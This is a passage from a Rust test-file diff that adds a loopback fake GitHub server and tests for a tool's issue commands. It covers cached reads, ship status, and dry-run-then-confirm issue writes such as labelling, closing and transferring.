@@ -4310,7 +4310,7 @@ mod mcp {
         let list = c.request("tools/list", serde_json::json!({ "_meta": meta }));
         assert_eq!(
             list["result"]["tools"].as_array().unwrap().len(),
-            17,
+            20,
             "{list}"
         );
         let found = c.request(
@@ -4424,6 +4424,18 @@ mod mcp {
         requests: Vec<&'static str>,
         /// The variables of each mutation.
         mutations: Vec<serde_json::Value>,
+        /// NEX-425: the issue astral-sh/uv#22579, as its detail answers
+        /// it (cut from a real answer); the write context is built from
+        /// it.
+        issue: serde_json::Value,
+        /// Each issue mutation's field and variables, in order.
+        issue_mutations: Vec<(String, serde_json::Value)>,
+        /// A transfer was sent: a read by node ID answers the issue in
+        /// astral-sh/ruff.
+        moved: bool,
+        /// A failure for the issue mutation at this position (0: the
+        /// first), instead of its answer.
+        fail_issue_step: Option<(usize, Answer)>,
     }
 
     /// A fake GitHub on a loopback port (NEX-174). A debug build of ngt
@@ -4444,12 +4456,22 @@ mod mcp {
             let mut node = fixture["data"]["repository"]["pullRequest"].clone();
             node["repository"]["isPrivate"] = true.into();
             let head = node["headRefOid"].as_str().unwrap().to_owned();
+            let issue: serde_json::Value = serde_json::from_str(include_str!(
+                "../../github/tests/fixtures/issue_detail_uv_22579.json"
+            ))
+            .unwrap();
+            let mut issue = issue["data"]["repository"]["issue"].clone();
+            issue["repository"]["isPrivate"] = true.into();
             let state = std::sync::Arc::new(std::sync::Mutex::new(FakeState {
                 node,
                 head,
                 fail: None,
                 requests: Vec::new(),
                 mutations: Vec::new(),
+                issue,
+                issue_mutations: Vec::new(),
+                moved: false,
+                fail_issue_step: None,
             }));
             let listener = std::net::TcpListener::bind("127.0.0.1:0").unwrap();
             let url = format!(
@@ -4505,6 +4527,15 @@ mod mcp {
         fn mutations(&self) -> Vec<serde_json::Value> {
             self.state.lock().unwrap().mutations.clone()
         }
+
+        /// Change the issue the fake answers with (NEX-425).
+        fn edit_issue(&self, edit: impl FnOnce(&mut serde_json::Value)) {
+            edit(&mut self.state.lock().unwrap().issue);
+        }
+
+        fn issue_mutations(&self) -> Vec<(String, serde_json::Value)> {
+            self.state.lock().unwrap().issue_mutations.clone()
+        }
     }
 
     /// Answer the HTTP/1.1 requests of one connection until it closes.
@@ -4543,6 +4574,16 @@ mod mcp {
                 Some(rest) => rest_answer(rest, &mut state.lock().unwrap()),
                 None => answer(&body, &mut state.lock().unwrap()),
             };
+            // NEX-425: status 0 drops the connection with no answer;
+            // 1 waits 3 s first, past a short read timeout.
+            match status {
+                0 => return,
+                1 => {
+                    std::thread::sleep(std::time::Duration::from_secs(3));
+                    return;
+                }
+                _ => {}
+            }
             let mut out = format!(
                 "HTTP/1.1 {status} X\r\nContent-Type: application/json\r\nContent-Length: {}\r\n",
                 answer.len()
@@ -4603,6 +4644,8 @@ mod mcp {
         let vars = &body["variables"];
         let kind = if query.trim_start().starts_with("mutation") {
             "mutation"
+        } else if let Some(kind) = issue_kind(query, vars) {
+            kind
         } else if query.contains("codeowners") {
             "path_facts"
         } else if query.contains("latestReviews(first: 20)") {
@@ -4625,6 +4668,14 @@ mod mcp {
         s.requests.push(kind);
         if s.fail.as_ref().is_some_and(|f| f.0 == kind) {
             return s.fail.take().unwrap().1;
+        }
+        if kind == "mutation"
+            && vars["id"] == s.issue["id"]
+            && s.fail_issue_step
+                .as_ref()
+                .is_some_and(|(n, _)| *n == s.issue_mutations.len())
+        {
+            return s.fail_issue_step.take().unwrap().1;
         }
         let data = match kind {
             "viewer" => {
@@ -4689,9 +4740,14 @@ mod mcp {
                     "reviews": { "nodes": [] }, "latestReviews": { "nodes": [] }
                 }
             }),
+            "mutation" if vars["id"] == s.issue["id"] => issue_mutation(query, vars, s),
             "mutation" if query.contains("addComment") => {
                 s.mutations.push(vars.clone());
                 serde_json::json!({ "addComment": { "commentEdge": { "node": { "id": "IC_1" } } } })
+            }
+            "issue" | "issue_node" | "issue_ctx" | "issue_label" | "issue_assignable"
+            | "issue_duplicate" | "issue_target" | "issue_search" => {
+                return issue_answer(kind, vars, s);
             }
             _ => {
                 return (
@@ -4703,6 +4759,175 @@ mod mcp {
             }
         };
         (200, None, serde_json::json!({ "data": data }).to_string())
+    }
+
+    /// NEX-425: the kind of an issue request, by its query's own words.
+    fn issue_kind(query: &str, vars: &serde_json::Value) -> Option<&'static str> {
+        Some(
+            if query.contains("...IssueRow") && query.contains("search(") {
+                "issue_search"
+            } else if query.contains("...IssueDetail") && vars.get("number").is_some() {
+                "issue"
+            } else if query.contains("...IssueDetail") {
+                "issue_node"
+            } else if query.contains("viewerPermission") && query.contains("issue(number") {
+                "issue_ctx"
+            } else if query.contains("label(name: $label)") {
+                "issue_label"
+            } else if query.contains("name: $name) { assignableUsers(") {
+                // The PR write context asks for `assignableUsers` too,
+                // under `node(id:)`.
+                "issue_assignable"
+            } else if query.contains("issue(number: $number) { id number repository") {
+                "issue_duplicate"
+            } else if query.contains("hasIssuesEnabled") {
+                "issue_target"
+            } else {
+                return None;
+            },
+        )
+    }
+
+    /// A GraphQL `NOT_FOUND`, as GitHub answers a name it has not.
+    fn not_found(path: &[&str]) -> Answer {
+        let mut data = serde_json::Value::Null;
+        for p in path.iter().rev() {
+            data = serde_json::json!({ *p: data });
+        }
+        (
+            200,
+            None,
+            serde_json::json!({ "data": data, "errors": [{ "type": "NOT_FOUND",
+                "path": path, "message": "Could not resolve to a node." }] })
+            .to_string(),
+        )
+    }
+
+    /// The answer to one issue read (NEX-425), from the fake's issue.
+    fn issue_answer(kind: &str, vars: &serde_json::Value, s: &FakeState) -> Answer {
+        let i = &s.issue;
+        let ruff = serde_json::json!({ "databaseId": 523043277, "id": "R_kgDOHy0BzQ",
+            "nameWithOwner": "astral-sh/ruff", "isPrivate": true, "viewerPermission": "WRITE",
+            "hasIssuesEnabled": true, "isArchived": false, "owner": { "login": "astral-sh" } });
+        let id_of = |name: &str| format!("LA_{name}");
+        let data = match kind {
+            "issue_search" => {
+                let mut d = serde_json::from_str::<serde_json::Value>(include_str!(
+                    "../../github/tests/fixtures/issue_search_uv_closed_linked.json"
+                ))
+                .unwrap()["data"]
+                    .clone();
+                d["search"]["pageInfo"] =
+                    serde_json::json!({ "hasNextPage": false, "endCursor": null });
+                d["search"]["issueCount"] = 25.into();
+                d
+            }
+            "issue" => serde_json::json!({ "repository": { "issue": i } }),
+            "issue_node" if s.moved => {
+                let mut moved = i.clone();
+                moved["id"] = "I_moved".into();
+                moved["number"] = 999.into();
+                moved["repository"] = serde_json::json!({ "databaseId": 523043277,
+                    "id": "R_kgDOHy0BzQ", "nameWithOwner": "astral-sh/ruff", "isPrivate": true });
+                moved["transfers"] = serde_json::json!({ "nodes": [ { "__typename":
+                    "TransferredEvent", "fromRepository": { "databaseId": 699532645 } } ] });
+                serde_json::json!({ "node": moved })
+            }
+            "issue_node" => serde_json::json!({ "node": i }),
+            "issue_ctx" => {
+                let labels: Vec<serde_json::Value> = i["labels"]["nodes"]
+                    .as_array()
+                    .unwrap()
+                    .iter()
+                    .map(|l| {
+                        serde_json::json!({ "id": id_of(l["name"].as_str().unwrap()),
+                        "name": l["name"] })
+                    })
+                    .collect();
+                let actors: Vec<serde_json::Value> = i["assignedActors"]["nodes"]
+                    .as_array()
+                    .unwrap()
+                    .iter()
+                    .map(|a| {
+                        serde_json::json!({ "__typename": a["__typename"],
+                        "id": format!("U_{}", a["login"].as_str().unwrap()), "login": a["login"] })
+                    })
+                    .collect();
+                serde_json::json!({ "viewer": { "login": fixture::LOGIN }, "repository": {
+                    "databaseId": i["repository"]["databaseId"], "id": "R_kgDOKbIFZQ",
+                    "nameWithOwner": "astral-sh/uv",
+                    "isPrivate": true, "viewerPermission": "WRITE", "hasIssuesEnabled": true,
+                    "isArchived": false, "owner": { "login": "astral-sh" },
+                    "issue": { "id": i["id"], "number": i["number"], "state": i["state"],
+                        "stateReason": i["stateReason"], "updatedAt": i["updatedAt"],
+                        "locked": false,
+                        "labels": { "totalCount": labels.len(), "nodes": labels },
+                        "assignedActors": { "totalCount": actors.len(), "nodes": actors } } } })
+            }
+            "issue_label" => {
+                let name = vars["label"].as_str().unwrap_or_default();
+                let label = ["bug", "docs", "needs-info"]
+                    .contains(&name)
+                    .then(|| serde_json::json!({ "id": id_of(name), "name": name }));
+                serde_json::json!({ "repository": { "label": label } })
+            }
+            "issue_assignable" => {
+                let login = vars["login"].as_str().unwrap_or_default();
+                let nodes: Vec<serde_json::Value> = ["charliermarsh", "octocat"]
+                    .iter()
+                    .filter(|l| l.contains(login))
+                    .map(|l| serde_json::json!({ "id": format!("U_{l}"), "login": l }))
+                    .collect();
+                serde_json::json!({ "repository": { "assignableUsers": {
+                    "totalCount": nodes.len(), "nodes": nodes } } })
+            }
+            "issue_duplicate" if vars["number"] == 23202 => serde_json::json!({ "repository": {
+                "issue": { "id": "I_kwDOKbIFZc8AAAABd-Ff3g", "number": 23202,
+                    "repository": { "nameWithOwner": "astral-sh/uv" } } } }),
+            "issue_duplicate" => return not_found(&["repository", "issue"]),
+            "issue_target" if vars["name"] == "ruff" && vars["owner"] == "astral-sh" => {
+                serde_json::json!({ "repository": ruff })
+            }
+            // Another owner's repo of that name.
+            "issue_target" if vars["name"] == "ruff" => {
+                let mut other = ruff.clone();
+                other["databaseId"] = 1.into();
+                other["id"] = "R_other".into();
+                other["nameWithOwner"] = format!("{}/ruff", vars["owner"].as_str().unwrap()).into();
+                other["owner"]["login"] = vars["owner"].clone();
+                serde_json::json!({ "repository": other })
+            }
+            _ => return not_found(&["repository"]),
+        };
+        (200, None, serde_json::json!({ "data": data }).to_string())
+    }
+
+    /// The answer to one issue mutation (NEX-425): it keeps the field
+    /// and the variables, and answers as GitHub does.
+    fn issue_mutation(
+        query: &str,
+        vars: &serde_json::Value,
+        s: &mut FakeState,
+    ) -> serde_json::Value {
+        let field = [
+            "addComment",
+            "addLabelsToLabelable",
+            "removeLabelsFromLabelable",
+            "addAssigneesToAssignable",
+            "removeAssigneesFromAssignable",
+            "closeIssue",
+            "reopenIssue",
+            "transferIssue",
+        ]
+        .into_iter()
+        .find(|f| query.contains(&format!("{f}(")))
+        .unwrap_or("unknown");
+        s.issue_mutations.push((field.to_owned(), vars.clone()));
+        if field == "transferIssue" {
+            s.moved = true;
+        }
+        serde_json::json!({ field: { "issue": { "id": "x" }, "labelable": { "__typename": "Issue" },
+            "assignable": { "__typename": "Issue" }, "commentEdge": { "node": { "id": "IC_1" } } } })
     }
 
     /// `pr_status` from the cache, without the time of the call.
@@ -5816,5 +6041,769 @@ mod mcp {
         assert_eq!(status, Some(0), "{stderr}");
         let log = sb.log_text();
         assert!(log.contains("pr_write_send refuses every call"), "{log}");
+    }
+
+    /// NEX-425: the issue the fake GitHub serves.
+    const ISSUE: &str = "astral-sh/uv#22579";
+
+    /// JSON output with every `*_ms` time masked, for golden files.
+    fn masked_times(out: &std::process::Output) -> serde_json::Value {
+        fn mask(v: &mut serde_json::Value) {
+            match v {
+                serde_json::Value::Object(m) => {
+                    for (k, x) in m.iter_mut() {
+                        if k.ends_with("_ms") && !x.is_null() {
+                            *x = "[time]".into();
+                        } else {
+                            mask(x);
+                        }
+                    }
+                }
+                serde_json::Value::Array(a) => a.iter_mut().for_each(mask),
+                _ => {}
+            }
+        }
+        let mut v: serde_json::Value = serde_json::from_slice(&out.stdout)
+            .unwrap_or_else(|e| panic!("not JSON ({e}): {out:?}"));
+        mask(&mut v);
+        v
+    }
+
+    /// NEX-425: `issue list`, `issue status` and `issue show` read the
+    /// cache, and GitHub first with `--sync`; their records are golden.
+    /// A read that fails says so with its exit status, and the cache
+    /// stays as it was; a stored rate limit holds the next read.
+    #[test]
+    fn issue_reads_are_golden_and_a_failed_sync_keeps_the_cache() {
+        let sb = Sandbox::new("issue-reads");
+        let gh = FakeGitHub::start();
+        let env = gh.env();
+        let env: Vec<(&str, &str)> = env.iter().map(|(k, v)| (*k, v.as_str())).collect();
+        let run = |args: &[&str], env: &[(&str, &str)]| {
+            let mut a = vec!["issue"];
+            a.extend_from_slice(args);
+            a.push("--json");
+            sb.run(&a, env)
+        };
+        // No cache yet.
+        let out = run(&["status", ISSUE], &[("GH_TOKEN", "x")]);
+        assert_eq!(out.status.code(), Some(4), "{out:?}");
+
+        // The first tab, read from GitHub.
+        let out = run(&["list", "--sync"], &env);
+        assert_eq!(out.status.code(), Some(0), "{out:?}");
+        assert!(
+            gh.requests().contains(&"issue_search"),
+            "{:?}",
+            gh.requests()
+        );
+        let list = masked_times(&out);
+        assert_eq!(list["meta"]["tab"], "Assigned");
+        assert_eq!(list["end"]["count"], 25);
+        insta::assert_json_snapshot!("issue_list_json_is_golden", list);
+        assert_eq!(masked_times(&run(&["list"], &[])), list, "from the cache");
+        let out = run(&["list", "--repo", "astral-sh/uv", "--limit", "2"], &[]);
+        let two = masked_times(&out);
+        assert_eq!(two["end"]["count"], 2);
+        assert_eq!(two["end"]["more"], true);
+        assert_eq!(two["meta"]["repo"], "astral-sh/uv");
+        let none = masked_times(&run(&["list", "--repo", "cli/cli"], &[]));
+        assert_eq!(none["end"]["count"], 0);
+        gh.fail_next(
+            "issue_search",
+            502,
+            None,
+            serde_json::json!({ "message": "no" }),
+        );
+        let out = run(&["list", "--sync"], &env);
+        assert_eq!(out.status.code(), Some(1), "{out:?}");
+        assert_eq!(json_error(&out)["error"]["code"], "host");
+        let after = masked_times(&run(&["list"], &[]));
+        assert_eq!(after["items"], list["items"], "the stored rows stay");
+        assert_eq!(after["meta"]["error"], "host", "{after}");
+
+        // One issue's fix chain and text, read from GitHub by number.
+        let out = run(&["status", ISSUE, "--sync"], &env);
+        assert_eq!(out.status.code(), Some(0), "{out:?}");
+        assert!(gh.requests().contains(&"issue"), "{:?}", gh.requests());
+        let status = masked_times(&out);
+        insta::assert_json_snapshot!("issue_status_json_is_golden", status);
+        let item = &status["items"][0];
+        assert_eq!(item["fix"], "merged", "{item}");
+        assert_eq!(item["closed_by"], "commit", "{item}");
+        assert_eq!(item["ship"], "unknown", "{item}");
+        assert_eq!(item["ship_unknown"], "not_placed", "{item}");
+        assert_eq!(status["meta"]["trust"]["confidentiality"], "private");
+        let out = run(&["show", ISSUE], &[]);
+        assert_eq!(out.status.code(), Some(0), "{out:?}");
+        insta::assert_json_snapshot!("issue_show_json_is_golden", masked_times(&out));
+
+        // Flags they do not take, and an issue not stored.
+        for bad in [
+            &["status", ISSUE, "--limit", "3"][..],
+            &["show", ISSUE, "--after", "x"],
+            &["list", "--fields", "x"],
+            &["list", "--tab", "Nope"],
+            &["list", "--limit", "0"],
+        ] {
+            let out = run(bad, &[]);
+            assert_eq!(out.status.code(), Some(2), "{bad:?}: {out:?}");
+        }
+        let out = run(&["status", "astral-sh/uv#1"], &[]);
+        assert_eq!(out.status.code(), Some(4), "{out:?}");
+
+        // A rate limit on the read: exit 5, the stored issue stays, and
+        // the next read sends nothing while the limit holds.
+        gh.fail_next(
+            "issue_node",
+            429,
+            Some(("retry-after", "600")),
+            serde_json::json!({ "message": "You have exceeded a secondary rate limit." }),
+        );
+        let out = run(&["status", ISSUE, "--sync"], &env);
+        assert_eq!(out.status.code(), Some(5), "{out:?}");
+        assert_eq!(json_error(&out)["error"]["code"], "rate_limited");
+        assert_eq!(masked_times(&run(&["status", ISSUE], &[])), status);
+        let asked = gh.requests().len();
+        let out = run(&["show", ISSUE, "--sync"], &env);
+        assert_eq!(out.status.code(), Some(5), "{out:?}");
+        let reads: Vec<_> = gh.requests()[asked..]
+            .iter()
+            .filter(|k| **k != "viewer")
+            .copied()
+            .collect();
+        assert!(reads.is_empty(), "read during the hold: {reads:?}");
+    }
+
+    /// NEX-425: `issue list`, `issue status` and the MCP tools `issues`
+    /// and `issue_status` say whether a fix shipped as the issues view
+    /// does (NEX-422), from one store: the view's own read of the tab
+    /// (`issue_rows`) gives the ship each one must match. A reverted fix
+    /// is `reverted`, never a release; an open issue whose fix merged
+    /// has no release; an issue closed as not planned gets no ship claim,
+    /// only where its linked PR is; a fix in another repo names that
+    /// repo's release, through its PR.
+    #[test]
+    fn issue_ships_say_what_the_issues_view_says() {
+        use ngt_core::issues::{Ship, Standing};
+        let sb = Sandbox::new("issue-ships");
+        let events = fixture::Events::new(&sb.root.join("cache"), &sb.root.join("state"));
+        let tab = ngt_core::issues::Tab::defaults().remove(0);
+        events.store_issue_ships(&tab.key, ngt_core::time::now_ms());
+
+        // The issues view's answer, and whether its row shows a tag.
+        let view = events
+            .rt_block(events.cache.issue_rows(tab.key.clone(), 50))
+            .unwrap();
+        let tui: Vec<(u64, Ship, bool)> = fixture::SHIP_ISSUES
+            .iter()
+            .map(|n| {
+                let i = view.issues.iter().find(|i| i.record.number == *n).unwrap();
+                (*n, i.ship.clone(), i.ship.tagged(Standing::of(&i.record)))
+            })
+            .collect();
+        let tag = |release: &str| Ship::In {
+            release: release.into(),
+            prerelease: false,
+        };
+        assert_eq!(
+            tui,
+            [
+                (101, Ship::Reverted, true),
+                (102, Ship::MergedOpen, false),
+                (103, tag("v1.0.0"), false),
+                (104, tag("v2.0.0"), true),
+                (105, tag("v1.0.0"), true),
+            ]
+        );
+        // The same answers in JSON: (issue, ship, release, ship_pr).
+        let want = [
+            (101, "reverted", None, "org/app#11"),
+            (102, "merged_open", None, "org/app#12"),
+            (103, "not_claimed", Some("v1.0.0"), "org/app#13"),
+            (104, "released", Some("v2.0.0"), "org/lib#14"),
+            (105, "released", Some("v1.0.0"), "org/app#15"),
+        ];
+        let check = |item: &serde_json::Value,
+                     (n, ship, release, pr): (u64, &str, Option<&str>, &str)| {
+            assert_eq!(item["number"], n, "{item}");
+            assert_eq!(item["ship"], ship, "#{n}: {item}");
+            assert_eq!(
+                item["ship_unknown"],
+                serde_json::Value::Null,
+                "#{n}: {item}"
+            );
+            assert_eq!(item["release"], serde_json::json!(release), "#{n}: {item}");
+            assert_eq!(item["ship_pr"], pr, "#{n}: {item}");
+            assert_eq!(item["fix"], "merged", "#{n}: {item}");
+        };
+        let out = sb.run(&["issue", "list", "--json"], &[]);
+        assert_eq!(out.status.code(), Some(0), "{out:?}");
+        let list = masked_times(&out);
+        let items = list["items"].as_array().unwrap();
+        assert_eq!(items.len(), want.len(), "{list}");
+        for w in want {
+            check(items.iter().find(|i| i["number"] == w.0).unwrap(), w);
+        }
+        insta::assert_json_snapshot!("issue_ships_list_json", list);
+        let mut mcp = Client::start(&sb, &[], &[]);
+        mcp.initialize();
+        let tool = mcp.call("issues", serde_json::json!({}));
+        assert_eq!(tool["isError"], false, "{tool}");
+        let rows = tool["structuredContent"]["items"].as_array().unwrap();
+        assert_eq!(rows.len(), want.len(), "{tool}");
+        for w in want {
+            check(rows.iter().find(|i| i["number"] == w.0).unwrap(), w);
+        }
+        for w in want {
+            let issue = format!("org/app#{}", w.0);
+            let out = sb.run(&["issue", "status", &issue, "--json"], &[]);
+            assert_eq!(out.status.code(), Some(0), "{out:?}");
+            check(&masked_times(&out)["items"][0], w);
+            let tool = mcp.call("issue_status", serde_json::json!({ "issue": issue }));
+            assert_eq!(tool["isError"], false, "{tool}");
+            check(&tool["structuredContent"]["items"][0], w);
+        }
+        let (code, _, stderr) = mcp.finish();
+        assert_eq!(code, Some(0), "{stderr}");
+    }
+
+    /// One issue write's case: the command after `issue`, a change of the
+    /// fake's issue before it, and the mutations it must send.
+    type IssueCase = (
+        &'static [&'static str],
+        fn(&mut serde_json::Value),
+        &'static [(&'static str, &'static str)],
+    );
+
+    /// The fake's issue, open (as after a reopen).
+    fn reopened(i: &mut serde_json::Value) {
+        i["state"] = "OPEN".into();
+        i["stateReason"] = "REOPENED".into();
+        i["closedAt"] = serde_json::Value::Null;
+    }
+
+    /// NEX-425: every issue write. The dry run reads the issue and sends
+    /// nothing (exit 6); an issue that changed since the dry run is held
+    /// back (exit 11) and nothing is sent; a write GitHub refuses is
+    /// `host_refused` (exit 12) and the rest is not sent; with the plan
+    /// it goes out once, each step with IDs only.
+    #[test]
+    fn every_issue_write_is_planned_held_and_sent_once() {
+        let sb = Sandbox::new("issue-writes");
+        let gh = FakeGitHub::start();
+        let env = gh.env();
+        let env: Vec<(&str, &str)> = env.iter().map(|(k, v)| (*k, v.as_str())).collect();
+        let cases: &[IssueCase] = &[
+            (
+                &["comment", ISSUE, "--body", "Fixed in 0.9.3, thanks."],
+                |_| {},
+                &[("addComment", "body")],
+            ),
+            (
+                &["label", ISSUE, "--add", "docs", "--remove", "bug"],
+                |_| {},
+                &[
+                    ("addLabelsToLabelable", "labels"),
+                    ("removeLabelsFromLabelable", "labels"),
+                ],
+            ),
+            (
+                &[
+                    "assign",
+                    ISSUE,
+                    "--add",
+                    "octocat",
+                    "--remove",
+                    "charliermarsh",
+                ],
+                |_| {},
+                &[
+                    ("addAssigneesToAssignable", "users"),
+                    ("removeAssigneesFromAssignable", "users"),
+                ],
+            ),
+            (&["reopen", ISSUE], |_| {}, &[("reopenIssue", "id")]),
+            (
+                &["close", ISSUE, "--duplicate-of", "#23202"],
+                reopened,
+                &[("closeIssue", "duplicate")],
+            ),
+            (
+                &["close", ISSUE, "--reason", "not_planned"],
+                reopened,
+                &[("closeIssue", "reason")],
+            ),
+            (
+                &["transfer", ISSUE, "astral-sh/ruff"],
+                reopened,
+                &[("transferIssue", "repo")],
+            ),
+        ];
+        let original = gh.state.lock().unwrap().issue.clone();
+        for (args, setup, want) in cases {
+            gh.edit_issue(|i| *i = original.clone());
+            gh.edit_issue(*setup);
+            let mut line = vec!["--json", "issue"];
+            line.extend_from_slice(args);
+            let sent = gh.issue_mutations().len();
+            let mutations =
+                |gh: &FakeGitHub| gh.requests().iter().filter(|k| **k == "mutation").count();
+
+            // The dry run.
+            let dry = sb.run(&line, &env);
+            assert_eq!(dry.status.code(), Some(6), "{args:?}: {dry:?}");
+            let plan: serde_json::Value = serde_json::from_slice(&dry.stdout).unwrap();
+            assert_eq!(plan["meta"]["confirm"], false, "{plan}");
+            assert_eq!(plan["meta"]["issue"], ISSUE, "{plan}");
+            assert_eq!(
+                plan["meta"]["trust"]["confidentiality"], "private",
+                "{plan}"
+            );
+            assert_eq!(plan["items"][0]["outcome"], "would_send", "{plan}");
+            assert_eq!(plan["end"]["sent"], false);
+            let steps = plan["items"][0]["steps"].as_array().unwrap();
+            assert_eq!(steps.len(), want.len(), "{plan}");
+            let plan_id = plan["meta"]["plan_id"].as_str().unwrap().to_owned();
+            let mut confirmed = line.clone();
+            confirmed.extend(["--confirm", plan_id.as_str()]);
+            assert_eq!(gh.issue_mutations().len(), sent, "{args:?}: a dry run sent");
+            let asked = mutations(&gh);
+
+            // Changed on GitHub since the dry run: held back.
+            gh.edit_issue(|i| i["updatedAt"] = "2026-11-17T08:00:00Z".into());
+            let out = sb.run(&confirmed, &env);
+            assert_eq!(out.status.code(), Some(11), "{args:?}: {out:?}");
+            let e = json_error(&out);
+            assert_eq!(e["error"]["code"], "plan_stale", "{e}");
+            let said = e["error"]["message"].as_str().unwrap();
+            assert!(said.contains("issue changed"), "{said}");
+            assert_eq!(mutations(&gh), asked, "{args:?}: sent after a change");
+            gh.edit_issue(|i| i["updatedAt"] = original["updatedAt"].clone());
+
+            // GitHub refuses the first step: nothing else is sent.
+            gh.fail_next(
+                "mutation",
+                200,
+                None,
+                serde_json::json!({ "data": { "x": null }, "errors": [{
+                    "type": "UNPROCESSABLE", "path": ["x"],
+                    "message": "Could not change the issue." }] }),
+            );
+            let out = sb.run(&confirmed, &env);
+            assert_eq!(out.status.code(), Some(12), "{args:?}: {out:?}");
+            assert_eq!(json_error(&out)["error"]["code"], "host_refused");
+            assert_eq!(mutations(&gh), asked + 1, "{args:?}: sent once");
+            assert_eq!(gh.issue_mutations().len(), sent);
+
+            // The plan still matches: each step goes out once.
+            let out = sb.run(&confirmed, &env);
+            assert_eq!(out.status.code(), Some(0), "{args:?}: {out:?}");
+            let done: serde_json::Value = serde_json::from_slice(&out.stdout).unwrap();
+            assert_eq!(done["items"][0]["outcome"], "sent", "{done}");
+            assert_eq!(done["end"]["sent"], true);
+            assert_eq!(done["meta"]["plan_id"], plan_id.as_str());
+            let got = gh.issue_mutations()[sent..].to_vec();
+            assert_eq!(got.len(), want.len(), "{args:?}: {got:?}");
+            for ((field, vars), (want_field, key)) in got.iter().zip(want.iter()) {
+                assert_eq!(field, want_field, "{args:?}");
+                assert_eq!(vars["id"], original["id"], "{args:?}");
+                assert!(!vars[*key].is_null(), "{args:?}: {vars}");
+            }
+        }
+        // What each send named, by ID.
+        let all = gh.issue_mutations();
+        let by = |f: &str| all.iter().find(|(x, _)| x == f).unwrap().1.clone();
+        assert_eq!(by("addComment")["body"], "Fixed in 0.9.3, thanks.");
+        assert_eq!(
+            by("addLabelsToLabelable")["labels"],
+            serde_json::json!(["LA_docs"])
+        );
+        assert_eq!(
+            by("removeLabelsFromLabelable")["labels"],
+            serde_json::json!(["LA_bug"])
+        );
+        assert_eq!(
+            by("addAssigneesToAssignable")["users"],
+            serde_json::json!(["U_octocat"])
+        );
+        assert_eq!(
+            by("removeAssigneesFromAssignable")["users"],
+            serde_json::json!(["U_charliermarsh"])
+        );
+        let closes: Vec<_> = all.iter().filter(|(f, _)| f == "closeIssue").collect();
+        assert_eq!(closes[0].1["reason"], "DUPLICATE");
+        assert_eq!(closes[0].1["duplicate"], "I_kwDOKbIFZc8AAAABd-Ff3g");
+        assert_eq!(closes[1].1["reason"], "NOT_PLANNED");
+        assert_eq!(closes[1].1["duplicate"], serde_json::Value::Null);
+        assert_eq!(by("transferIssue")["repo"], "R_kgDOHy0BzQ");
+        // After the transfer the read finds the issue in astral-sh/ruff:
+        // its old row says where it went.
+        let out = sb.run(&["--json", "issue", "status", ISSUE], &[]);
+        let v: serde_json::Value = serde_json::from_slice(&out.stdout).unwrap();
+        assert_eq!(v["items"][0]["moved_to"], "issue:gh:523043277:999", "{v}");
+        let log = sb.log_text();
+        assert!(
+            !log.contains("Fixed in 0.9.3"),
+            "host-bound text in the log"
+        );
+        assert!(!log.contains("Could not change"), "host text in the log");
+    }
+
+    /// NEX-425: the plan says what each write does in words; a transfer
+    /// says plainly that the issue moves. Refusals need no question and
+    /// send nothing: a label the repo lacks, a person it cannot assign,
+    /// a close of a closed issue, a duplicate that is no issue, a
+    /// transfer to a repo GitHub does not find.
+    #[test]
+    fn issue_plans_say_what_happens_and_refuse_what_github_would() {
+        let sb = Sandbox::new("issue-plans");
+        let gh = FakeGitHub::start();
+        let env = gh.env();
+        let env: Vec<(&str, &str)> = env.iter().map(|(k, v)| (*k, v.as_str())).collect();
+        let run = |args: &[&str]| {
+            let mut a = vec!["--json", "issue"];
+            a.extend_from_slice(args);
+            sb.run(&a, &env)
+        };
+        // GitHub documents moving open issues only (review of #603).
+        let out = run(&["transfer", ISSUE, "astral-sh/ruff"]);
+        assert_eq!(out.status.code(), Some(2), "{out:?}");
+        let message = json_error(&out)["error"]["message"].clone();
+        assert!(message.as_str().unwrap().contains("is closed"), "{message}");
+        let original = gh.state.lock().unwrap().issue.clone();
+        gh.edit_issue(reopened);
+        let out = run(&["transfer", ISSUE, "astral-sh/ruff"]);
+        assert_eq!(out.status.code(), Some(6), "{out:?}");
+        insta::assert_json_snapshot!("issue_transfer_plan_is_golden", masked_times(&out));
+        let plan: serde_json::Value = serde_json::from_slice(&out.stdout).unwrap();
+        let row = &plan["items"][0];
+        assert_eq!(row["moves"], true);
+        assert_eq!(row["to"], "astral-sh/ruff");
+        assert_eq!(row["lines"][0], "MOVE astral-sh/uv#22579 to astral-sh/ruff");
+        assert!(
+            row["lines"][1].as_str().unwrap().contains("new number"),
+            "{row}"
+        );
+        // From a private repo: the plan says who can read it there.
+        let lines = row["lines"].as_array().unwrap();
+        assert!(
+            lines.contains(&"readers of astral-sh/ruff can read it".into()),
+            "{row}"
+        );
+        for (args, says) in [
+            (&["transfer", ISSUE, "astral-sh/nope"][..], "no repo"),
+            (&["transfer", ISSUE, "other/ruff"], "one owner"),
+        ] {
+            let out = run(args);
+            assert_eq!(out.status.code(), Some(2), "{args:?}: {out:?}");
+            let message = json_error(&out)["error"]["message"].clone();
+            assert!(
+                message.as_str().unwrap().contains(says),
+                "{args:?}: {message}"
+            );
+        }
+        gh.edit_issue(|i| *i = original.clone());
+        // A label the issue has already is skipped and said.
+        let out = run(&["label", ISSUE, "--add", "bug", "--add", "docs"]);
+        assert_eq!(out.status.code(), Some(6), "{out:?}");
+        insta::assert_json_snapshot!("issue_label_plan_is_golden", masked_times(&out));
+        let plan: serde_json::Value = serde_json::from_slice(&out.stdout).unwrap();
+        assert_eq!(plan["items"][0]["add"], serde_json::json!(["docs"]));
+        assert_eq!(
+            plan["items"][0]["skipped"],
+            serde_json::json!(["astral-sh/uv#22579 has the label `bug` already"])
+        );
+        for (args, says) in [
+            (&["label", ISSUE, "--add", "wontfix"][..], "has no label"),
+            (&["label", ISSUE, "--add", "bug"], "nothing to change"),
+            (&["assign", ISSUE, "--add", "mallory"], "cannot be assigned"),
+            (&["close", ISSUE], "closed already"),
+            (&["label", ISSUE], "--add or --remove"),
+            (&["close", ISSUE, "--reason", "duplicate"], "--duplicate-of"),
+            (&["comment", ISSUE, "--body", " "], "empty"),
+        ] {
+            let out = run(args);
+            assert_eq!(out.status.code(), Some(2), "{args:?}: {out:?}");
+            let message = json_error(&out)["error"]["message"].clone();
+            assert!(
+                message.as_str().unwrap().contains(says),
+                "{args:?}: {message}"
+            );
+        }
+        gh.edit_issue(reopened);
+        let out = run(&["close", ISSUE, "--duplicate-of", "astral-sh/uv#22578"]);
+        assert_eq!(out.status.code(), Some(2), "{out:?}");
+        let message = json_error(&out)["error"]["message"].clone();
+        assert!(message.as_str().unwrap().contains("no issue"), "{message}");
+        // A stable ID names the repo by its numeric ID: when the name now
